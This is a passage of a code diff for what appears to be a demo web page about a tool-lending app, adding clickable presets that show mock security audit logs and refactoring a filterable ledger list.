+          log: '<span class="tok-key">Headers Audited:</span>\n  X-LendLoop-Timestamp : 1796587060 (<span class="tok-bad">Δ = 340s &gt; 300s</span>)\n  Action               : <span class="tok-bad">401 REJECTED (stale_timestamp)</span>\n\nAudit: Replay attempt dropped prior to Convex write.'
+        },
+        public: {
+          label: 'Sanitized · 0 PII Exposed',
+          color: 'var(--emerald-ink)',
+          desc: 'Unauthenticated catalog projection strips owner IDs, display names, conditions, descriptions, and borrower history server-side.',
+          title: 'convex/tools.ts:listPublicCatalog',
+          log: '<span class="tok-key">Server Projection (Unauthenticated /)</span>\n[\n  {\n    "_id": "tl_049a",\n    "name": "Hammer Drill 18V",\n    "category": "Power Tools",\n    "status": "available"\n  }\n]\n<span class="tok-pass">✓</span> Owner IDs, names &amp; loan history omitted server-side'
+        }
+      };
+      document.querySelectorAll('.lend-preset').forEach(function (btn) {
+        btn.addEventListener('click', function () {
+          const d = lendPresets[btn.getAttribute('data-lend')];
+          if (!d) return;
+          document.querySelectorAll('.lend-preset').forEach(b => b.setAttribute('aria-pressed', b === btn ? 'true' : 'false'));
+          const lbl = document.getElementById('lend-score-label');
+          lbl.textContent = d.label;
+          lbl.style.color = d.color;
+          document.getElementById('lend-desc').textContent = d.desc;
+          document.getElementById('lend-term-title').textContent = d.title;
+          document.getElementById('lend-term-pre').innerHTML = d.log;
+        });
+      });
+
+      // 11. Filterable Ledger
       const filterBtns = Array.from(document.querySelectorAll('.filter-btn'));
       const rows = Array.from(document.querySelectorAll('#ledger-list .ledger-row'));
       const statusEl = document.getElementById('ledger-status');
-
       filterBtns.forEach(function (btn) {
         btn.addEventListener('click', function () {
-          const filter = btn.getAttribute('data-filter');
-          filterBtns.forEach(function (b) {
-            b.setAttribute('aria-pressed', b === btn ? 'true' : 'false');
-          });
+          const f = btn.getAttribute('data-filter');
+          filterBtns.forEach(b => b.setAttribute('aria-pressed', b === btn ? 'true' : 'false'));
           let shown = 0;
-          rows.forEach(function (row) {
-            const match = filter === 'all' || row.getAttribute('data-category') === filter;
-            row.hidden = !match;
+          rows.forEach(function (r) {
+            const match = f === 'all' || r.getAttribute('data-category') === f;
+            r.hidden = !match;
             if (match) shown += 1;
           });
-          if (statusEl) {
-            statusEl.textContent = 'Showing ' + shown + ' of ' + rows.length + ' entries';
-          }
+          if (statusEl) statusEl.textContent = 'Showing ' + shown + ' of ' + rows.length + ' entries';
         });
       });
     })();
